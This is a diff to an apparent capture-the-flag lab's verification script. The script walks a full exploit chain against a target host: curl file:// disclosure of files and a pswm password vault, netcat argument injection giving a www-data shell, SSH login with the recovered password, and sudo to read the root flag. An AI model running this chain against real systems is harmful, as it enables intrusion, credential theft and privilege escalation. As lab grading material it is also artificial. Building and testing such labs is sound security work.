@@ -12,6 +12,8 @@ import cryptocode
 import paramiko
 
 BASE=os.getenv("TARGET_URL", "http://down-target")
+EXPECTED_FILE=os.environ["EXPECTED_FILE_FLAG"]
+EXPECTED_WEB=os.environ["EXPECTED_WEB_FLAG"]
 EXPECTED_USER=os.environ["EXPECTED_USER_FLAG"]
 EXPECTED_ROOT=os.environ["EXPECTED_ROOT_FLAG"]
 TARGET_IP=socket.gethostbyname("down-target")
@@ -31,7 +33,11 @@ assert "expertmode" in source and "FILTER_VALIDATE_IP" in source
 assert "escapeshellcmd" in source
 expert=request("/index.php?expertmode=tcp")
 assert "Port" in expert
-print("PASS: real curl file:// bypass and hidden TCP page")
+file_disclosure=html.unescape(request(fields={"url":"http:// file:///var/www/html/user_aeT1xa.txt"}))
+assert EXPECTED_FILE in file_disclosure, "File-read Flag not accessible through native curl"
+print("PASS: Stage 1 original curl file:// disclosure -> exact independent File-read Flag; hidden TCP page")
+unprivileged_ssh_flag=html.unescape(request(fields={"url":"http:// file:///home/aleks/user.txt"}))
+assert EXPECTED_USER not in unprivileged_ssh_flag, "SSH Flag unexpectedly readable as www-data"
 
 server=socket.socket(socket.AF_INET,socket.SOCK_STREAM)
 server.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1)
@@ -45,7 +51,7 @@ def collect():
         conn,_=server.accept()
         with conn:
             conn.settimeout(10)
-            conn.sendall(b"id; cat /var/www/html/user_aeT1xa.txt; cat /home/aleks/.local/share/pswm/pswm; echo END_DOWN\n")
+            conn.sendall(b"id; cat /home/www-data/web.txt; cat /home/aleks/.local/share/pswm/pswm; echo END_DOWN\n")
             limit=time.monotonic()+9
             while time.monotonic()<limit:
                 part=conn.recv(8192)
@@ -65,8 +71,8 @@ thread.start()
 threading.Thread(target=trigger,daemon=True).start()
 thread.join(19)
 shell=output["bytes"].decode("utf-8",errors="replace")
-assert "uid=33(www-data)" in shell and EXPECTED_USER in shell,(output["error"],shell[:1000])
-print("PASS: real netcat argument injection -> www-data -> exact User Flag")
+assert "uid=33(www-data)" in shell and EXPECTED_WEB in shell,(output["error"],shell[:1000])
+print("PASS: Stage 2 actual netcat argument injection -> www-data -> independent Web Shell Flag")
 
 # Read from the filesystem, not a synthetic API or fixture.
 vault=html.unescape(request(fields={"url":"http:// file:///home/aleks/.local/share/pswm/pswm"}))
@@ -100,6 +106,9 @@ def ssh_run(command):
 
 status,identity=ssh_run("id -un")
 assert status==0 and identity.strip()=="aleks"
+status,ssh_flag=ssh_run("cat /home/aleks/user.txt")
+assert status==0 and EXPECTED_USER in ssh_flag, "Real aleks SSH user cannot retrieve protected User Flag"
+print("PASS: Stage 3 PSWM password recovery -> real SSH aleks -> independent SSH User Flag")
 status,forbidden=ssh_run("cat /root/root.txt")
 assert status!=0,"Unprivileged SSH account can read root Flag"
 stdin,stdout,stderr=ssh.exec_command("sudo -S -p '' /bin/sh -c 'id -u; cat /root/root.txt'",get_pty=True,timeout=15)
@@ -109,4 +118,4 @@ escalated=stdout.read().decode(errors="replace")
 assert stdout.channel.recv_exit_status()==0,escalated
 assert "0" in escalated.splitlines() and EXPECTED_ROOT in escalated,escalated
 ssh.close()
-print("PASS: SSH password recovered from PSWM -> aleks -> genuine sudo UID 0 -> exact Root Flag")
+print("PASS: Stage 4 original sudo with password -> UID 0 -> independent Root Flag")
